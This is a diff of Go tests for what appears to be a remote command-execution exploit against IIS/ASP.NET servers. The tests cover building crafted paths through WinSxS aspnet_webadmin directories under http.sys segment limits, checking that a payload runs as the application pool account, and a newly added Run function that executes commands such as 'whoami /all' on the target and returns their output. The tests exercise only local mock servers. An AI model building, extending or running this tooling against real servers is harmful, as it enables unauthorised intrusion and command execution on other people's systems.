@@ -43,13 +43,13 @@ func TestPayloadMatchesReference(t *testing.T) {
 	if got := payloadText(kindRead); got != wantRead {
 		t.Fatalf("read payload differs from the reference:\n got %q\nwant %q", got, wantRead)
 	}
-	if got := commandLine(VerifiedCommand); got != wantCommand {
+	if got := commandLine(VerifyCommand); got != wantCommand {
 		t.Fatalf("command line differs from the reference:\n got %q\nwant %q", got, wantCommand)
 	}
 }
 
 func TestUniversalPathMatchesReference(t *testing.T) {
-	rel := "Windows/WinSxS/" + winsxsFallback[0] + "/default.aspx"
+	rel := "Windows/WinSxS/" + ParseCandidates(winsxsText)[0] + "/default.aspx"
 	got, err := buildPathUniversal(rel, "/", payloadText(kindSpawn), "deadbeef", dotsDefault, maxSegmentDefault)
 	if err != nil {
 		t.Fatal(err)
@@ -158,8 +158,8 @@ func siteOf(t *testing.T, raw string) Site {
 
 func TestVerifyAcceptsOnlyACompleteAccountName(t *testing.T) {
 	srv := exploitServer(t, "iis apppool\\defaultapppool\r\n")
-	got := Verify(context.Background(), siteOf(t, srv.URL), 2*time.Second)
-	if !got.Verified || got.Output != "iis apppool\\defaultapppool" {
+	got := Verify(context.Background(), siteOf(t, srv.URL), Config{}, 2*time.Second)
+	if !got.Verified || got.Stdout != "iis apppool\\defaultapppool" {
 		t.Fatalf("result: %+v", got)
 	}
 	if !got.Attempted || got.SpawnStatus != http.StatusInternalServerError || got.ReadStatus != http.StatusOK {
@@ -174,7 +174,7 @@ func TestVerifyRejectsReflectedOrTruncatedOutput(t *testing.T) {
 		"<pre>iis apppool\\defaultapppool</pre>\r\n",
 	} {
 		srv := exploitServer(t, stdout)
-		got := Verify(context.Background(), siteOf(t, srv.URL), 2*time.Second)
+		got := Verify(context.Background(), siteOf(t, srv.URL), Config{}, 2*time.Second)
 		if got.Verified {
 			t.Fatalf("accepted output %q: %+v", stdout, got)
 		}
@@ -193,8 +193,8 @@ func TestVerifyWithoutMarkerIsNotVerified(t *testing.T) {
 		w.WriteHeader(http.StatusOK)
 	}))
 	t.Cleanup(srv.Close)
-	got := Verify(context.Background(), siteOf(t, srv.URL), 500*time.Millisecond)
-	if got.Verified || got.Output != "" {
+	got := Verify(context.Background(), siteOf(t, srv.URL), Config{}, 500*time.Millisecond)
+	if got.Verified || got.Stdout != "" {
 		t.Fatalf("result: %+v", got)
 	}
 	if !got.Attempted {
@@ -205,11 +205,108 @@ func TestVerifyWithoutMarkerIsNotVerified(t *testing.T) {
 func TestVerifyStopsOnCancel(t *testing.T) {
 	ctx, cancel := context.WithCancel(context.Background())
 	cancel()
-	got := Verify(ctx, Site{Scheme: "http", Host: "192.0.2.1", Port: 80}, time.Second)
+	got := Verify(ctx, Site{Scheme: "http", Host: "192.0.2.1", Port: 80}, Config{}, time.Second)
 	if got.Verified {
 		t.Fatalf("cancelled verification verified a host: %+v", got)
 	}
 	if !strings.Contains(got.Reason, "stopped") {
 		t.Fatalf("reason: %q", got.Reason)
+	}
+}
+
+func TestEmbeddedCandidatesCoverDotNetVersions(t *testing.T) {
+	list := ParseCandidates(winsxsText)
+	if len(list) < 50 {
+		t.Fatalf("embedded list has %d entries, want the full cross-version set", len(list))
+	}
+	seen := map[string]bool{}
+	for _, name := range list {
+		if seen[name] {
+			t.Fatalf("duplicate candidate %s", name)
+		}
+		seen[name] = true
+		if strings.Contains(name, "#") {
+			t.Fatalf("comment leaked into %q", name)
+		}
+	}
+	// The list must span the .NET Framework generations, not one build.
+	var hasNet2, hasNet4, hasArm bool
+	for _, name := range list {
+		switch {
+		case strings.Contains(name, "_netfx-aspnet_webadmin"):
+			hasNet2 = true
+		case strings.Contains(name, "_netfx4-aspnet_webadmin"):
+			hasNet4 = true
+		}
+		if strings.HasPrefix(name, "arm64_") {
+			hasArm = true
+		}
+	}
+	if !hasNet2 || !hasNet4 || !hasArm {
+		t.Fatalf(".NET coverage gap: net2=%v net4=%v arm64=%v", hasNet2, hasNet4, hasArm)
+	}
+}
+
+func TestParseCandidatesKeepsOrderAndDropsComments(t *testing.T) {
+	text := "# header\nb_dir  # note\na_dir\n\nb_dir\n"
+	got := ParseCandidates(text)
+	if len(got) != 2 || got[0] != "b_dir" || got[1] != "a_dir" {
+		t.Fatalf("candidates: %v", got)
+	}
+	if paths := landingPaths([]string{"dir", "Windows/WinSxS/x/default.aspx"}); paths[0] != "Windows/WinSxS/dir/default.aspx" || paths[1] != "Windows/WinSxS/x/default.aspx" {
+		t.Fatalf("landing paths: %v", paths)
+	}
+}
+
+func TestRunReturnsCommandStdoutAndStderr(t *testing.T) {
+	srv := httptest.NewServer(http.HandlerFunc(func(w http.ResponseWriter, r *http.Request) {
+		if r.Header.Get(cmdHeader) != "" {
+			w.WriteHeader(http.StatusInternalServerError)
+			return
+		}
+		w.WriteHeader(http.StatusOK)
+		w.Write([]byte("user info\r\n---\r\nNEMESIIS-END\r\nwarning: partial\r\n"))
+	}))
+	t.Cleanup(srv.Close)
+
+	got := Run(context.Background(), siteOf(t, srv.URL), Config{}, "whoami /all", 2*time.Second)
+	if !got.Executed || got.Verified {
+		t.Fatalf("result: %+v", got)
+	}
+	if got.Stdout != "user info\r\n---" {
+		t.Fatalf("stdout: %q", got.Stdout)
+	}
+	if got.Stderr != "warning: partial" {
+		t.Fatalf("stderr: %q", got.Stderr)
+	}
+	if got.Command != "whoami /all" {
+		t.Fatalf("command: %q", got.Command)
+	}
+	if got.Landing == "" {
+		t.Fatalf("landing page not recorded: %+v", got)
+	}
+}
+
+func TestRunRejectsEmptyCommand(t *testing.T) {
+	got := Run(context.Background(), Site{Host: "192.0.2.1", Port: 80}, Config{}, "  ", time.Second)
+	if got.Executed || !strings.Contains(got.Reason, "empty command") {
+		t.Fatalf("result: %+v", got)
+	}
+}
+
+func TestRunUsesConfiguredSegmentLimitAndDots(t *testing.T) {
+	cfg := Config{Dots: 3, MaxSegment: 120}
+	if _, err := buildPathUniversal("Windows/WinSxS/x/default.aspx", "/", payloadText(kindSpawn), "deadbeef", cfg.Dots, cfg.MaxSegment); err == nil {
+		t.Fatal("a payload over the configured segment limit must be rejected")
+	}
+	path, err := buildPathUniversal("Windows/WinSxS/x/default.aspx", "/", "a", "deadbeef", cfg.Dots, cfg.MaxSegment)
+	if err != nil {
+		t.Fatal(err)
+	}
+	if strings.Count(path, "/...") != 3 {
+		t.Fatalf("dots were not applied: %s", path)
+	}
+	if _, err := buildPathUniversal("Windows/x/default.aspx", "/", payloadText(kindSpawn), "deadbeef", dotsDefault, 0); err != nil {
+		t.Fatalf("a zero limit must fall back to the http.sys default: %v", err)
 	}
 }
